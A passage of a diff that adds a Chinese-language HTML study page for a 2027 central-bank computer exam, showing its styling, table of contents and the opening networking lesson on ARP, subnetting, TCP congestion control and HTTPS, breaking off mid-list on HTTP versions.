@@ -1,0 +1,1628 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="light" data-size="md">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#1d4ed8">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<link rel="manifest" href="./manifest.json">
+<link rel="icon" href="./icon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="./icon.svg">
+<title>计算机核心基础深度精讲｜2027央行计算机岗五科专攻</title>
+<style>
+:root {
+  --bg: #f6f8fb;
+  --surface: #ffffff;
+  --surface-2: #f0f4f9;
+  --border: #dfe5ef;
+  --border-strong: #c5d0e0;
+  --text: #1b2432;
+  --text-2: #475569;
+  --text-3: #64748b;
+  --accent: #0f62fe;
+  --accent-soft: #edf4ff;
+  --accent-border: #bdd6ff;
+  --emerald: #047857;
+  --emerald-soft: #ecfdf5;
+  --emerald-border: #a7f3d0;
+  --amber: #b45309;
+  --amber-soft: #fffbeb;
+  --amber-border: #fde68a;
+  --crimson: #b91c1c;
+  --crimson-soft: #fef2f2;
+  --crimson-border: #fecaca;
+  --purple: #6d28d9;
+  --purple-soft: #f5f3ff;
+  --purple-border: #ddd6fe;
+  --code-bg: #171e29;
+  --code-fg: #e2e8f0;
+  --inline-code-bg: #edf1f7;
+  --inline-code-fg: #be123c;
+  --shadow: 0 2px 14px rgba(15, 23, 42, .055);
+  --sidebar-w: 278px;
+  --topbar-h: 56px;
+  --font-size: 15.5px;
+}
+[data-theme="dark"] {
+  --bg: #0e131b;
+  --surface: #151c27;
+  --surface-2: #1c2534;
+  --border: #283447;
+  --border-strong: #3c4d69;
+  --text: #e5ecf6;
+  --text-2: #b2bfd2;
+  --text-3: #8293ab;
+  --accent: #60a5fa;
+  --accent-soft: rgba(59, 130, 246, .15);
+  --accent-border: rgba(96, 165, 250, .35);
+  --emerald: #34d399;
+  --emerald-soft: rgba(16, 185, 129, .13);
+  --emerald-border: rgba(52, 211, 153, .3);
+  --amber: #fbbf24;
+  --amber-soft: rgba(245, 158, 11, .13);
+  --amber-border: rgba(251, 191, 36, .3);
+  --crimson: #f87171;
+  --crimson-soft: rgba(239, 68, 68, .13);
+  --crimson-border: rgba(248, 113, 113, .3);
+  --purple: #c4b5fd;
+  --purple-soft: rgba(139, 92, 246, .14);
+  --purple-border: rgba(196, 181, 253, .3);
+  --code-bg: #0a0e15;
+  --code-fg: #e2e8f0;
+  --inline-code-bg: #232f42;
+  --inline-code-fg: #fda4af;
+  --shadow: 0 4px 18px rgba(0, 0, 0, .35);
+}
+[data-size="sm"] { --font-size: 14px; }
+[data-size="md"] { --font-size: 15.5px; }
+[data-size="lg"] { --font-size: 17.5px; }
+
+* { box-sizing: border-box; }
+html { scroll-behavior: smooth; }
+body {
+  margin: 0; background: var(--bg); color: var(--text);
+  font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Hiragino Sans GB", "Microsoft YaHei", "Segoe UI", sans-serif;
+  font-size: var(--font-size); line-height: 1.78; -webkit-font-smoothing: antialiased;
+}
+#read-progress {
+  position: fixed; top: 0; left: 0; height: 3px; width: 0%;
+  background: linear-gradient(90deg, #0f62fe, #f59e0b, #10b981);
+  z-index: 1200; transition: width .1s linear;
+}
+.topbar {
+  position: fixed; top: 0; left: 0; right: 0; height: var(--topbar-h);
+  background: var(--surface); border-bottom: 1px solid var(--border);
+  display: flex; align-items: center; justify-content: space-between;
+  padding: 0 16px; gap: 10px; z-index: 1000;
+}
+.topbar-left { display: flex; align-items: center; gap: 10px; min-width: 0; }
+.menu-toggle {
+  display: none; width: 36px; height: 36px; border-radius: 8px;
+  border: 1px solid var(--border); background: var(--surface-2); color: var(--text);
+  cursor: pointer; font-size: 18px; align-items: center; justify-content: center;
+}
+.brand { font-weight: 700; font-size: 15px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.brand small { color: var(--text-3); font-weight: 500; margin-left: 6px; font-size: 12.5px; }
+.topbar-center { display: flex; align-items: center; gap: 8px; }
+.chip {
+  display: inline-flex; align-items: center; gap: 5px;
+  padding: 4px 10px; border-radius: 999px; font-size: 12px; font-weight: 600; white-space: nowrap;
+}
+.chip-lesson { background: var(--accent-soft); color: var(--accent); border: 1px solid var(--accent-border); }
+.chip-quiz { background: var(--emerald-soft); color: var(--emerald); border: 1px solid var(--emerald-border); }
+.topbar-actions { display: flex; align-items: center; gap: 6px; }
+.tool-btn {
+  display: inline-flex; align-items: center; gap: 4px;
+  padding: 5px 10px; border-radius: 7px; border: 1px solid var(--border);
+  background: var(--surface-2); color: var(--text); font-size: 12.5px; font-weight: 500;
+  cursor: pointer; white-space: nowrap; transition: all .15s;
+}
+.tool-btn:hover { border-color: var(--accent); color: var(--accent); }
+.tool-btn.active { background: var(--accent); color: #fff; border-color: var(--accent); }
+
+.sidebar {
+  position: fixed; top: var(--topbar-h); left: 0; bottom: 0; width: var(--sidebar-w);
+  background: var(--surface); border-right: 1px solid var(--border);
+  display: flex; flex-direction: column; z-index: 900; transition: transform .22s ease;
+}
+.sidebar-head { padding: 12px; border-bottom: 1px solid var(--border); }
+.guide-note {
+  font-size: 12px; color: var(--text-2); background: var(--amber-soft);
+  border: 1px solid var(--amber-border); border-radius: 8px; padding: 8px 10px; line-height: 1.5;
+}
+.toc-scroll { flex: 1; overflow-y: auto; padding: 10px 10px 28px; }
+.toc-item {
+  display: flex; align-items: center; justify-content: space-between; gap: 6px;
+  padding: 7px 10px; margin-bottom: 3px; border-radius: 8px;
+  text-decoration: none; color: var(--text-2); font-size: 13px; font-weight: 600;
+  transition: all .14s;
+}
+.toc-item:hover { background: var(--surface-2); color: var(--accent); }
+.toc-item.active { background: var(--accent-soft); color: var(--accent); }
+.toc-sub {
+  display: block; padding: 2.5px 10px 2.5px 24px; margin-bottom: 2px;
+  text-decoration: none; color: var(--text-3); font-size: 11.8px; border-radius: 6px;
+}
+.toc-sub:hover { background: var(--surface-2); color: var(--accent); }
+.toc-badge {
+  font-size: 10.5px; padding: 1px 6px; border-radius: 999px;
+  background: var(--surface-2); color: var(--text-3); flex-shrink: 0;
+}
+.toc-item.done .toc-badge { background: var(--emerald-soft); color: var(--emerald); }
+
+.main { margin-left: var(--sidebar-w); padding: calc(var(--topbar-h) + 22px) 26px 88px; }
+.container {
+  max-width: 920px; margin: 0 auto; background: var(--surface);
+  border: 1px solid var(--border); border-radius: 14px;
+  padding: 34px 40px 56px; box-shadow: var(--shadow);
+}
+.hero {
+  background: linear-gradient(135deg, var(--accent-soft), var(--amber-soft));
+  border: 1px solid var(--accent-border);
+  border-radius: 12px; padding: 22px 24px; margin-bottom: 28px;
+}
+.hero-tag {
+  display: inline-block; font-size: 12px; font-weight: 700;
+  padding: 3px 10px; border-radius: 999px; background: var(--amber); color: #fff;
+  margin-bottom: 8px;
+}
+.hero h1 { margin: 0 0 8px; font-size: 24.5px; line-height: 1.35; }
+.hero p { margin: 0 0 12px; color: var(--text-2); font-size: 14.5px; }
+.pill-row { display: flex; flex-wrap: wrap; gap: 7px; }
+.pill-row span {
+  font-size: 12px; font-weight: 600; padding: 4px 10px; border-radius: 8px;
+  background: var(--surface); border: 1px solid var(--border); color: var(--text);
+}
+
+.lesson { margin-top: 40px; padding-top: 8px; scroll-margin-top: calc(var(--topbar-h) + 14px); }
+.lesson-header {
+  display: flex; align-items: center; justify-content: space-between; gap: 12px;
+  padding: 13px 16px; border-radius: 10px;
+  background: var(--surface-2); border-left: 5px solid var(--accent); margin-bottom: 18px;
+}
+.lesson-header h2 { margin: 0; font-size: 19px; line-height: 1.35; }
+.lesson-sub { font-size: 12px; color: var(--text-3); display: block; margin-top: 2px; font-weight: 500; }
+.done-btn {
+  flex-shrink: 0; padding: 5px 12px; border-radius: 999px; font-size: 12px; font-weight: 600;
+  border: 1px solid var(--border-strong); background: var(--surface); color: var(--text-2);
+  cursor: pointer; transition: all .15s;
+}
+.done-btn:hover { border-color: var(--emerald); color: var(--emerald); }
+.done-btn.is-done { background: var(--emerald); color: #fff; border-color: var(--emerald); }
+
+h3 {
+  margin: 24px 0 10px; font-size: 16.5px; color: var(--text);
+  border-bottom: 1px dashed var(--border); padding-bottom: 5px;
+  scroll-margin-top: calc(var(--topbar-h) + 16px);
+}
+h4 { margin: 16px 0 8px; font-size: 15px; color: var(--accent); }
+p { margin: 0 0 11px; }
+ul, ol { margin: 4px 0 13px; padding-left: 22px; }
+li { margin: 4px 0; }
+strong { font-weight: 700; color: var(--text); }
+
+.box {
+  margin: 14px 0 18px; padding: 14px 16px; border-radius: 10px;
+  border: 1px solid var(--border); background: var(--surface-2);
+}
+.box-analogy { background: var(--amber-soft); border-color: var(--amber-border); border-left: 4px solid var(--amber); }
+.box-exam { background: var(--crimson-soft); border-color: var(--crimson-border); border-left: 4px solid var(--crimson); }
+.box-key { background: var(--accent-soft); border-color: var(--accent-border); border-left: 4px solid var(--accent); }
+.box-good { background: var(--emerald-soft); border-color: var(--emerald-border); border-left: 4px solid var(--emerald); }
+.box-title { font-weight: 700; font-size: 14.5px; margin-bottom: 6px; display: flex; align-items: center; gap: 6px; }
+
+code {
+  font-family: "JetBrains Mono", "SFMono-Regular", Menlo, Consolas, monospace;
+  font-size: .88em; background: var(--inline-code-bg); color: var(--inline-code-fg);
+  padding: 1.5px 5px; border-radius: 4px;
+}
+.code-block {
+  margin: 12px 0 16px; border-radius: 10px; overflow: hidden;
+  background: var(--code-bg); border: 1px solid var(--border);
+}
+.code-head {
+  display: flex; justify-content: space-between; align-items: center;
+  padding: 6px 12px; font-size: 12px; color: #94a3b8;
+  background: rgba(255,255,255,.05); border-bottom: 1px solid rgba(255,255,255,.08);
+}
+.code-block pre {
+  margin: 0; padding: 13px 16px; overflow-x: auto;
+  font-family: "JetBrains Mono", Menlo, Consolas, monospace;
+  font-size: 13.3px; line-height: 1.65; color: var(--code-fg);
+}
+.kw { color: #7dd3fc; font-weight: 600; }
+.str { color: #86efac; }
+.num { color: #fcd34d; }
+.com { color: #94a3b8; font-style: italic; }
+.bad { color: #fca5a5; }
+.ok { color: #6ee7b7; }
+
+.table-wrap {
+  width: 100%; overflow-x: auto; margin: 10px 0 16px;
+  border: 1px solid var(--border); border-radius: 10px;
+}
+table { width: 100%; border-collapse: collapse; font-size: 13.6px; line-height: 1.55; }
+th, td {
+  padding: 8px 10px; border-bottom: 1px solid var(--border);
+  border-right: 1px solid var(--border); vertical-align: top;
+}
+th:last-child, td:last-child { border-right: none; }
+tr:last-child td { border-bottom: none; }
+thead th { background: var(--surface-2); font-weight: 700; white-space: nowrap; }
+.hl-row td { background: var(--emerald-soft) !important; }
+.warn-row td { background: var(--crimson-soft) !important; }
+
+.grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; margin: 12px 0 16px; }
+.grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin: 12px 0 16px; }
+.card { background: var(--surface-2); border: 1px solid var(--border); border-radius: 10px; padding: 14px; }
+.card h4 { margin-top: 0; margin-bottom: 6px; }
+.card p:last-child, .card ul:last-child { margin-bottom: 0; }
+
+.svg-wrap {
+  margin: 14px 0 18px; padding: 14px; background: var(--surface-2);
+  border: 1px solid var(--border); border-radius: 10px; overflow-x: auto; text-align: center;
+}
+.svg-wrap svg { max-width: 100%; height: auto; }
+.svg-caption { font-size: 12.5px; color: var(--text-3); margin-top: 8px; }
+
+.widget {
+  margin: 16px 0 22px; padding: 16px 18px;
+  border-radius: 12px; border: 1.5px solid var(--accent-border);
+  background: var(--surface); box-shadow: var(--shadow);
+}
+.widget-head {
+  display: flex; align-items: center; justify-content: space-between;
+  flex-wrap: wrap; gap: 10px; margin-bottom: 12px;
+}
+.widget-title { font-weight: 700; font-size: 15px; color: var(--accent); }
+.tab-group { display: flex; gap: 6px; flex-wrap: wrap; }
+.tab-btn {
+  padding: 5px 11px; border-radius: 8px; border: 1px solid var(--border-strong);
+  background: var(--surface-2); color: var(--text); font-size: 12.5px; font-weight: 600;
+  cursor: pointer; transition: all .15s;
+}
+.tab-btn.active { background: var(--accent); color: #fff; border-color: var(--accent); }
+.calc-row { display: flex; gap: 8px; flex-wrap: wrap; align-items: center; margin-bottom: 12px; }
+.calc-input {
+  padding: 7px 11px; border-radius: 8px; border: 1.5px solid var(--border-strong);
+  background: var(--surface-2); color: var(--text); font-family: monospace; font-size: 14px;
+  width: 210px;
+}
+.calc-btn {
+  padding: 7px 14px; border-radius: 8px; border: none;
+  background: var(--accent); color: #fff; font-weight: 700; font-size: 13px; cursor: pointer;
+}
+
+.quiz-box {
+  margin: 20px 0 10px; padding: 16px 18px;
+  border-radius: 12px; border: 1.5px solid var(--emerald-border);
+  background: var(--surface-2);
+}
+.quiz-box-title {
+  font-weight: 700; font-size: 15px; color: var(--emerald); margin-bottom: 12px;
+  display: flex; align-items: center; justify-content: space-between;
+}
+.q-item {
+  background: var(--surface); border: 1px solid var(--border);
+  border-radius: 10px; padding: 13px 15px; margin-bottom: 12px;
+}
+.q-item:last-child { margin-bottom: 0; }
+.q-stem { font-weight: 600; margin-bottom: 9px; font-size: 14.5px; }
+.q-opts { display: flex; flex-direction: column; gap: 6px; }
+.q-opt {
+  text-align: left; padding: 8px 12px; border-radius: 8px;
+  border: 1px solid var(--border); background: var(--surface-2);
+  color: var(--text); font-size: 13.8px; cursor: pointer; transition: all .14s;
+}
+.q-opt:hover:not(:disabled) { border-color: var(--accent); background: var(--accent-soft); }
+.q-opt.correct { background: var(--emerald-soft) !important; border-color: var(--emerald) !important; color: var(--emerald) !important; font-weight: 700; }
+.q-opt.wrong { background: var(--crimson-soft) !important; border-color: var(--crimson) !important; color: var(--crimson) !important; }
+.q-exp {
+  display: none; margin-top: 10px; padding: 9px 12px; border-radius: 8px;
+  font-size: 13.3px; line-height: 1.6; background: var(--accent-soft); border-left: 3px solid var(--accent);
+}
+.q-exp.show { display: block; }
+
+body.recite-mode .container strong {
+  background: var(--border-strong); color: transparent !important;
+  border-radius: 4px; padding: 0 4px; cursor: pointer; user-select: none;
+}
+body.recite-mode .container strong:hover,
+body.recite-mode .container strong.revealed {
+  background: var(--amber-soft); color: var(--text) !important; user-select: text;
+}
+body.recite-mode .hero strong, body.recite-mode .q-stem strong {
+  background: transparent; color: var(--text) !important; cursor: auto;
+}
+
+.overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,.42); z-index: 850; }
+#back-top {
+  position: fixed; right: 20px; bottom: 22px; width: 42px; height: 42px;
+  border-radius: 50%; border: 1px solid var(--border); background: var(--surface);
+  color: var(--text); box-shadow: var(--shadow); cursor: pointer; font-size: 18px;
+  display: none; align-items: center; justify-content: center; z-index: 950;
+}
+
+@media (max-width: 960px) {
+  .menu-toggle { display: inline-flex; }
+  .topbar-center, .brand small { display: none; }
+  .sidebar { transform: translateX(-100%); }
+  .sidebar.open { transform: translateX(0); }
+  .overlay.open { display: block; }
+  .main { margin-left: 0; padding: calc(var(--topbar-h) + 12px) 12px 70px; }
+  .container { padding: 20px 16px 40px; }
+  .grid-2, .grid-3 { grid-template-columns: 1fr; }
+  .tool-btn .btn-lbl { display: none; }
+}
+@media print {
+  #read-progress, .topbar, .sidebar, .overlay, #back-top, .done-btn { display: none !important; }
+  .main { margin: 0; padding: 0; }
+  .container { max-width: none; border: none; box-shadow: none; padding: 0; }
+  .q-exp { display: block !important; }
+}
+</style>
+</head>
+<body>
+<div id="read-progress"></div>
+
+<header class="topbar">
+  <div class="topbar-left">
+    <button class="menu-toggle" id="menu-toggle" type="button" aria-label="目录">☰</button>
+    <a class="tool-btn" href="./index.html" title="返回备考首页" style="text-decoration:none;padding:5px 8px">🏠</a>
+    <div class="brand">💻 计算机核心基础深度精讲 <small>计网 · 数据结构 · OS · 安全国密 · 计组</small></div>
+  </div>
+  <div class="topbar-center">
+    <span class="chip chip-lesson" id="lesson-chip">📚 进度 0/5 课</span>
+    <span class="chip chip-quiz" id="quiz-chip">✅ 答对 0/35 题</span>
+  </div>
+  <div class="topbar-actions">
+    <button class="tool-btn" id="recite-btn" type="button" title="挖空背诵模式">🧠 <span class="btn-lbl">背诵模式</span></button>
+    <button class="tool-btn" id="size-btn" type="button">A±</button>
+    <button class="tool-btn" id="theme-btn" type="button">🌙 <span class="btn-lbl">暗色</span></button>
+    <button class="tool-btn" type="button" onclick="window.print()">🖨️ <span class="btn-lbl">打印</span></button>
+  </div>
+</header>
+
+<div class="overlay" id="overlay"></div>
+
+<aside class="sidebar" id="sidebar">
+  <div class="sidebar-head">
+    <div class="guide-note">
+      <strong>2027 央行计算机基本盘（占专业课~70%）</strong><br>
+      彻底把计网、数据结构、操作系统、信息安全、计组五大课讲透原理 + 附子网计算器、页面置换演示器与 35 道交互题！
+    </div>
+  </div>
+  <nav class="toc-scroll" id="toc-nav">
+    <a class="toc-item" href="#lesson-1" data-lesson="lesson-1"><span>第 1 课：计算机网络深讲</span><span class="toc-badge">必考</span></a>
+    <a class="toc-sub" href="#c1-packet">跨网段封包与 ARP 真相</a>
+    <a class="toc-sub" href="#c1-subnet">🎮 交互式子网划分计算器</a>
+    <a class="toc-sub" href="#c1-tcp">TCP 握手挥手与拥塞曲线</a>
+    <a class="toc-sub" href="#c1-https">HTTPS 握手与 HTTP 演进</a>
+
+    <a class="toc-item" href="#lesson-2" data-lesson="lesson-2"><span>第 2 课：数据结构与算法</span><span class="toc-badge">必考</span></a>
+    <a class="toc-sub" href="#c2-stack">栈出栈合法性与循环队列</a>
+    <a class="toc-sub" href="#c2-tree">二叉树还原 SVG 与哈夫曼</a>
+    <a class="toc-sub" href="#c2-graph">图论四大算法原理直觉</a>
+    <a class="toc-sub" href="#c2-sort">八大排序原理与稳定性</a>
+
+    <a class="toc-item" href="#lesson-3" data-lesson="lesson-3"><span>第 3 课：操作系统深讲</span><span class="toc-badge">必考</span></a>
+    <a class="toc-sub" href="#c3-proc">进程五态 SVG 与调度手算</a>
+    <a class="toc-sub" href="#c3-pv">PV 防死锁与银行家手推</a>
+    <a class="toc-sub" href="#c3-mem">分页转换 + 🎮 页面置换器</a>
+
+    <a class="toc-item" href="#lesson-4" data-lesson="lesson-4"><span>第 4 课：信息安全与国密</span><span class="toc-badge">外汇核心</span></a>
+    <a class="toc-sub" href="#c4-crypto">SVG：加密 vs 签名 vs CA</a>
+    <a class="toc-sub" href="#c4-gm">国密 SM1/2/3/4/9 全表</a>
+    <a class="toc-sub" href="#c4-web">SQLi/XSS/CSRF 漏洞与修复</a>
+    <a class="toc-sub" href="#c4-dj">等保 2.0 与安全设备速判</a>
+
+    <a class="toc-item" href="#lesson-5" data-lesson="lesson-5"><span>第 5 课：计算机组成原理</span><span class="toc-badge">高频</span></a>
+    <a class="toc-sub" href="#c5-code">钟表秒懂补码与 IEEE 754</a>
+    <a class="toc-sub" href="#c5-cache">Cache 映射手算与 RAID 图</a>
+    <a class="toc-sub" href="#c5-pipe">指令流水线与 DMA 窃取</a>
+
+    <a class="toc-item" href="#final-exam" data-lesson="final-exam"><span>🎯 15题五科联考通关测</span><span class="toc-badge">15题</span></a>
+  </nav>
+</aside>
+
+<main class="main">
+  <div class="container" id="content-root">
+
+    <section class="hero">
+      <span class="hero-tag">2027 央行直属计算机类 · 五大核心基础课原理级精讲</span>
+      <h1>计算机核心基础深度通关（计网 · 数据结构 · OS · 安全国密 · 计组）</h1>
+      <p>面向长期做工程开发、大学基础课早已忘得差不多的在职程序员！拒绝“只抛结论不讲原因”，每一课全部配齐<strong>SVG 机制原理图 + 手算一步步推导 + 真实漏洞修复代码 + 交互式子网/置换演示器 + 35 道随堂与联考自测题</strong>，真正理解后考场遇变体题也能稳稳推出来！</p>
+      <div class="pill-row">
+        <span>🌐 计网（含交互子网计算器）</span>
+        <span>🌲 数据结构（SVG树图+八大排序）</span>
+        <span>⚙️ OS（调度手算+交互置换器）</span>
+        <span>🔐 安全国密（代码级攻防对照）</span>
+        <span>🔧 计组（钟表补码+Cache+RAID）</span>
+      </div>
+    </section>
+
+    <!-- ======================== LESSON 1: COMPUTER NETWORKS ======================== -->
+    <section class="lesson" id="lesson-1">
+      <div class="lesson-header">
+        <div>
+          <h2>第 1 课：计算机网络深度精讲（封包、子网、TCP 拥塞与 HTTPS）</h2>
+          <span class="lesson-sub">2027 考纲点名科目 · 客观题占比最高、最容易拿满分！</span>
+        </div>
+        <button class="done-btn" data-lesson="lesson-1" onclick="toggleLesson('lesson-1')">标记学完</button>
+      </div>
+
+      <h3 id="c1-packet">1.1 彻底搞懂分层与 ARP：一个跨网段数据包到底怎么送到服务器的？</h3>
+      <p>记住一个极易考错的核心铁律：<strong>数据包在互联网上跨越多台路由器转发时，「源/目的 IP 地址全程不变（NAT除外），但源/目的 MAC 地址每经过一跳路由器都会重新更换！」</strong>看图 1-1 瞬间明白：</p>
+
+      <div class="svg-wrap">
+        <svg viewBox="0 0 760 195" width="740" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,PingFang SC,Microsoft YaHei,sans-serif">
+          <defs>
+            <marker id="an" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1 L 10 5 L 0 9 z" fill="#2563eb"/>
+            </marker>
+          </defs>
+          <!-- Host A -->
+          <rect x="12" y="28" width="136" height="84" rx="8" fill="#eff6ff" stroke="#2563eb" stroke-width="1.6"/>
+          <text x="80" y="52" text-anchor="middle" font-size="12.5" font-weight="700" fill="#1e40af">主机 A（你的电脑）</text>
+          <text x="80" y="74" text-anchor="middle" font-size="11" fill="#1e293b">IP: 192.168.1.2</text>
+          <text x="80" y="94" text-anchor="middle" font-size="10.5" fill="#64748b">MAC: AA-AA</text>
+
+          <!-- Router -->
+          <rect x="304" y="20" width="152" height="100" rx="10" fill="#fffbeb" stroke="#d97706" stroke-width="1.6"/>
+          <text x="380" y="44" text-anchor="middle" font-size="12.5" font-weight="700" fill="#92400e">路由器（默认网关）</text>
+          <text x="380" y="66" text-anchor="middle" font-size="10.5" fill="#1e293b">左口: 192.168.1.1 (MAC: R1)</text>
+          <text x="380" y="86" text-anchor="middle" font-size="10.5" fill="#1e293b">右口: 10.0.0.1 (MAC: R2)</text>
+          <text x="380" y="106" text-anchor="middle" font-size="10" font-weight="700" fill="#b45309">拆旧MAC → 查路由 → 贴新MAC</text>
+
+          <!-- Server B -->
+          <rect x="612" y="28" width="136" height="84" rx="8" fill="#ecfdf5" stroke="#059669" stroke-width="1.6"/>
+          <text x="680" y="52" text-anchor="middle" font-size="12.5" font-weight="700" fill="#065f46">服务器 B（银行）</text>
+          <text x="680" y="74" text-anchor="middle" font-size="11" fill="#1e293b">IP: 10.0.0.5</text>
+          <text x="680" y="94" text-anchor="middle" font-size="10.5" fill="#64748b">MAC: BB-BB</text>
+
+          <!-- Hop 1 -->
+          <line x1="148" y1="70" x2="300" y2="70" stroke="#2563eb" stroke-width="2" marker-end="url(#an)"/>
+          <rect x="158" y="128" width="138" height="52" rx="6" fill="#fff" stroke="#93c5fd"/>
+          <text x="227" y="147" text-anchor="middle" font-size="10.5" font-weight="700" fill="#1e40af">第1跳帧（局域网内）</text>
+          <text x="227" y="162" text-anchor="middle" font-size="10" fill="#1e293b">IP: 192.168.1.2 → 10.0.0.5</text>
+          <text x="227" y="175" text-anchor="middle" font-size="10" font-weight="700" fill="#dc2626">MAC: AA-AA → R1(网关!)</text>
+
+          <!-- Hop 2 -->
+          <line x1="456" y1="70" x2="608" y2="70" stroke="#2563eb" stroke-width="2" marker-end="url(#an)"/>
+          <rect x="464" y="128" width="138" height="52" rx="6" fill="#fff" stroke="#6ee7b7"/>
+          <text x="533" y="147" text-anchor="middle" font-size="10.5" font-weight="700" fill="#065f46">第2跳帧（目标网段）</text>
+          <text x="533" y="162" text-anchor="middle" font-size="10" fill="#1e293b">IP: 192.168.1.2 → 10.0.0.5</text>
+          <text x="533" y="175" text-anchor="middle" font-size="10" font-weight="700" fill="#dc2626">MAC: R2 → BB-BB</text>
+        </svg>
+        <div class="svg-caption">图 1-1：快递类比 — IP 是终极收件人地址（全程不变），MAC 是每一程快递中转站的车牌号（每跳换新！）</div>
+      </div>
+
+      <ul>
+        <li><strong>ARP 协议考题陷阱</strong>：主机 A 发现 <code>10.0.0.5</code> 和自己不在同一子网，它发出的 <strong>ARP 广播请求问的是「默认网关 <code>192.168.1.1</code> 的 MAC 是多少？」</strong>（绝对不是问 <code>10.0.0.5</code> 的 MAC，因为 ARP 广播穿不过路由器！）。</li>
+        <li><strong>冲突域 vs 广播域终极口诀</strong>：<strong>集线器（物理层）</strong>啥都不隔；<strong>交换机（链路层）</strong>隔冲突域不隔广播域（划 VLAN 才隔广播域）；<strong>路由器（网络层）</strong>全隔！</li>
+      </ul>
+
+      <h3 id="c1-subnet">1.2 子网划分与 CIDR 超网（保姆级手算 + 🎮 交互计算器！）</h3>
+      <p>别死背二进制！记住<strong>「步长（块大小）法」</strong>，任何子网划分题 20 秒口算完：</p>
+      <ol>
+        <li><strong>看斜杠 <code>/n</code> 定位变化字节</strong>：<code>/24~32</code> 在第 4 字节切；<code>/16~23</code> 在第 3 字节切；</li>
+        <li><strong>算这一字节的掩码值</strong>：借 1 位=<code>128</code>、2 位=<code>192</code>、3 位=<code>224</code>、4 位=<code>240</code>、5 位=<code>248</code>、6 位=<code>252</code>（规律：每次加 <code>128, 64, 32, 16, 8, 4, 2, 1</code>）；</li>
+        <li><strong>算步长 = <code>256 - 掩码值</code></strong>：子网起始网络号一定是步长的整数倍（<code>0, 步长, 2×步长...</code>）！把题目 IP 落进对应区间，<strong>区间头 = 网络地址，区间尾 = 广播地址</strong>，可用主机数 = <strong><code>2<sup>(32-n)</sup> - 2</code></strong>！</li>
+      </ol>
+
+      <!-- Interactive Subnet Calculator -->
+      <div class="widget" id="subnet-widget">
+        <div class="widget-head">
+          <div class="widget-title">🎮 交互式子网划分逐步演算器（输入任意 IP/前缀 或点真题案例！）</div>
+          <div class="tab-group">
+            <button class="tab-btn" onclick="runSubnet('192.168.10.138/26')">例1: /26 子网</button>
+            <button class="tab-btn" onclick="runSubnet('172.16.45.200/20')">例2: /20 B类切分</button>
+            <button class="tab-btn" onclick="runSubnet('10.1.2.77/29')">例3: /29 极小子网</button>
+          </div>
+        </div>
+        <div class="calc-row">
+          <input class="calc-input" id="subnet-in" value="192.168.10.138/26" placeholder="例如 192.168.1.100/27">
+          <button class="calc-btn" type="button" onclick="runSubnet()">一步步演示计算</button>
+        </div>
+        <div id="subnet-out"></div>
+      </div>
+
+      <h3 id="c1-tcp">1.3 TCP 三次握手/四次挥手本质 &amp; 拥塞控制数值曲线</h3>
+      <div class="grid-2">
+        <div class="card">
+          <h4>🤝 为什么握手 3 次、挥手 4 次？</h4>
+          <ul>
+            <li><strong>握手 3 次</strong>：必须确认<strong>双方收、发能力都正常</strong>（Client 发 SYN → Server 回 SYN+ACK 证明“Server 收发正常、Client 发正常” → Client 回 ACK 证明“Client 收正常”）；同时<strong>防止网络中滞留的过期旧 SYN 突然到达导致服务器白白建立僵尸连接</strong>。</li>
+            <li><strong>挥手 4 次</strong>：TCP 是<strong>全双工</strong>！Client 发 <code>FIN</code> 只代表“我发完了，但你还可以继续发给我”；所以 Server 先回 <code>ACK</code>（此时进入 <code>CLOSE_WAIT</code> 半关闭态），等 Server 把剩下数据发完后再发 <code>FIN</code>。</li>
+            <li><strong>为什么主动关闭方要等 <code>TIME_WAIT = 2MSL</code>？</strong> ① 万一最后 1 次 <code>ACK</code> 丢了，Server 重传 <code>FIN</code> 时 Client 还在，能重发 ACK；② 等旧连接滞留报文在全网彻底消亡，不污染后续新连接！</li>
+          </ul>
+        </div>
+        <div class="card">
+          <h4>🚦 TCP 拥塞控制完整数值走一遍！</h4>
+          <p>设初始门限 <code>ssthresh = 16</code>，<code>cwnd = 1</code>：</p>
+          <ul style="font-size:13px">
+            <li><strong>慢开始（指数×2）</strong>：RTT 1→5：<code>cwnd = 1 → 2 → 4 → 8 → 16</code>（撞上 <code>ssthresh=16</code>！）</li>
+            <li><strong>拥塞避免（线性+1）</strong>：RTT 6→13：<code>17 → 18 → ... → 24</code></li>
+            <li><strong>💥 发生「超时重传」（严重堵车）</strong>：<code>ssthresh = 24/2 = <strong>12</strong></code>，<strong><code>cwnd</code> 一杆打回 <code>1</code></strong>，重走慢开始：<code>1→2→4→8→12→13→14→15→16</code></li>
+            <li><strong>⚡ 收到「3个重复 ACK」（快重传+快恢复，轻度丢包）</strong>：<code>ssthresh = 16/2 = <strong>8</strong></code>，<strong><code>cwnd = 8</code>（不回1！）</strong>，直接线性加 1：<code>8 → 9 → 10...</code></li>
+          </ul>
+        </div>
+      </div>
+
+      <h3 id="c1-https">1.4 彻底理解 HTTPS（TLS 混合加密）与 HTTP/1.1→2.0→3.0 演进</h3>
+      <ul>
+        <li><strong>HTTPS 为什么要“混合加密”？</strong> ① 非对称加密（RSA/SM2）极安全但比对称加密慢几百倍；② 对称加密（AES/SM4）极快但密钥没法明文传给对方 → <strong>握手时用非对称安全协商出随机对称会话密钥，后续传输全部用对称加密！</strong></li>
+        <li><strong>CA 数字证书如何杀死“中间人攻击”？</strong> 如果服务器直接发裸公钥，中间人可以掉包换成黑客自己的公钥！所以服务器必须发由权威 CA 用 <strong>CA 私钥签过名的数字证书</strong>；你的浏览器/操作系统出厂就内置了权威根 CA 的公钥，验签发现公钥被改了 1 bit 立刻弹红屏拦截！</li>
+        <li><strong>HTTP 演进一句话抓住核心痛点（队头阻塞 Head-of-Line Blocking）</strong>：
+          <ul>
+            <li><strong>HTTP/1.1</strong>：默认长连接 Keep-Alive，但一条 TCP 连接上必须“请求1等响应1回来才能发请求2” → <strong>存在 HTTP 应用层队头阻塞</strong>；</li>
